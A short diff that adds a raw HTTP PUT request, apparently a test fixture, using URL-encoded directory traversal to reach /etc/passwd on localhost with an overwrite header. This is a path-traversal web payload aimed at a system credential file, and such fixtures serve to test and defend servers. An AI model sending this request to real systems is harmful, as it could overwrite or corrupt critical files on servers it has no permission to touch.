@@ -1,0 +1,5 @@
+PUT /w/a/files/..%2F..%2Fetc%2Fpasswd HTTP/1.1
+Host: localhost
+Overwrite: T
+Content-Length: 0
+
